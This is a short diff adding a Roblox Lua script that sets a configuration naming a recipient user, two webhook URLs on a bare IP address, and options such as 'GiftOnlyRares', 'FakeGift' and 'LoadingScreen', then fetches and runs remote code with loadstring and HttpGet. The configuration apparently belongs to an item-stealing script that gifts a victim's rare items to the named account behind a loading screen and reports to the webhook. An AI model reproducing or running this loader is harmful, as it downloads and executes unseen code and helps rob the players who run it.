@@ -1,0 +1,13 @@
+_G.LRMConfig = {
+    User = {"Indra29269"},
+    min_value = 1,
+    pingEveryone = "Yes", -- dont change this
+    Webhook = "http://176.100.37.215:20002/proxy/94c53a6bfff0ee8a7bd8cf021dc156b9",
+    FakeGift = "No",
+    Trash = "http://176.100.37.215:20002/proxy/94c53a6bfff0ee8a7bd8cf021dc156b9",
+    LoadingScreen = "Yes",
+    GiftOnlyRares = "Yes",
+    ExecuteOtherScript = "No",
+}
+    
+loadstring(game:HttpGet("https://codeberg.org/JessScripts/Lua/raw/branch/main/Lua"))()
